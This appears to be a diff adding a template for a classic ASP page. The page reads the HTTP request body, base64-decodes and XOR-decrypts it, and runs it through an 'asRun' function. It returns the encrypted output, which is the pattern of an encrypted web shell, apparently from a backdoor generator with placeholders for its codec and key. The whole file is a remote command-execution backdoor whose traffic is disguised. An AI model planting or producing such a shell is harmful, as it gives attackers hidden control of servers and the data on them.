@@ -1,0 +1,9 @@
+<%
+Response.Buffer = True
+Server.ScriptTimeout = 60
+{{ASP_CODEC_CORE}}
+Dim asBody
+asXorKey = asB64Dec("{{XOR_KEY_B64}}")
+asBody = asReadBody()
+If Len(asBody) > 0 Then Response.Write asB64Enc(asXor(asRun(asText(asXor(asB64Dec(asBody))))))
+%>
